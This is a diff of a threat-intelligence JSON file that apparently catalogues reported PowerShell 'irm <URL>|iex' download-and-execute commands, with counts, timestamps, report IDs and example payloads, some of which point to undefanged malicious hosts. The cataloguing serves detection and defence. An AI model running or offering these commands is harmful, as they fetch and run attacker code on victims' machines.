@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm <URL>|iex",
-    "DistinctPayloadCount": 224,
-    "ReportCount": 225,
+    "DistinctPayloadCount": 226,
+    "ReportCount": 227,
     "FirstSeen": "2026-12-09T06:04:05.058000+00:00",
-    "LastSeen": "2026-12-10T13:18:55.812000+00:00",
+    "LastSeen": "2026-12-10T19:21:35.426000+00:00",
     "ReportIds": [
       "cmxfq3bxh01fh0omlelt39xzg",
       "cmxfq3w9501hd0oml1vbefpya",
@@ -230,7 +230,9 @@
       "cmxh63j5t04la0omlbo2pxqn3",
       "cmxh63so004lr0oml1qscrvd6",
       "cmxhabw2g00q70omlcxobt2qc",
-      "cmxhl2ebe01hq0omlm4uc4huw"
+      "cmxhl2ebe01hq0omlm4uc4huw",
+      "cmxhxynzs01z60omlf13l7ghk",
+      "cmxhy0s5s021f0oml3vdbe0yr"
     ],
     "PayloadExamples": [
       "irm fastpkg64.cc/59r61y|iex",
@@ -257,6 +259,7 @@
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=33a4|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=33b5|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=3626|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=3722|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=3820|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=3a20|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=3a6e|iex",
@@ -410,6 +413,7 @@
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=71ef|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=7262|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=7468|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=76a5|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=7790|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=7e70|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=8021|iex",
@@ -461,10 +465,10 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 27,
-    "ReportCount": 27,
+    "DistinctPayloadCount": 28,
+    "ReportCount": 28,
     "FirstSeen": "2026-12-07T23:05:25.432000+00:00",
-    "LastSeen": "2026-12-10T17:01:43.022000+00:00",
+    "LastSeen": "2026-12-10T19:21:14.589000+00:00",
     "ReportIds": [
       "cmxdvp2sz023i0oml1yuppxyx",
       "cmxdxofmm02oy0oml2q3wlwd4",
@@ -492,7 +496,8 @@
       "cmxgymrn304970oml0v37x6ub",
       "cmxhgdjo901b80oml9tcgwh64",
       "cmxhl1k2x01gq0omlcml28v1f",
-      "cmxht0wiy01te0omlnqfk3e0c"
+      "cmxht0wiy01te0omlnqfk3e0c",
+      "cmxhy0c4302060omlqm7mtf7v"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -520,6 +525,7 @@
       "irm 'cloflare-codes.beer/ac1692b11f08b680'|iex;",
       "irm 'cloflare-codes.beer/b9a90f8b04dcafc7'|iex;",
       "irm 'cloflare-codes.beer/bf853bff1f998675'|iex;",
+      "irm 'cloflare-codes.beer/c3e590a23e13fac9'|iex;",
       "irm 'cloflare-codes.beer/c7849b8bc99aae6a'|iex;",
       "irm 'cloflare-codes.beer/e40c7d203563d38f'|iex;"
     ]
@@ -786,9 +792,9 @@
   {
     "Pattern": "IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
     "DistinctPayloadCount": 1,
-    "ReportCount": 8,
+    "ReportCount": 9,
     "FirstSeen": "2026-12-07T15:30:02.927000+00:00",
-    "LastSeen": "2026-12-10T13:18:58.873000+00:00",
+    "LastSeen": "2026-12-10T19:21:46.565000+00:00",
     "ReportIds": [
       "cmxdffgmq000i0omlp1sv54q7",
       "cmxdfhkjb005c0omlmfua0gf4",
@@ -797,7 +803,8 @@
       "cmxen37xz06030omlgy2cl2ck",
       "cmxenk2x0064f0omllbh1s292",
       "cmxgg9i7604sl0oml1kaqc7jf",
-      "cmxhl2gr201hz0oml3pq4b2wn"
+      "cmxhl2gr201hz0oml3pq4b2wn",
+      "cmxhy10rs021w0omlcwy96c55"
     ],
     "PayloadExamples": [
       "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX"
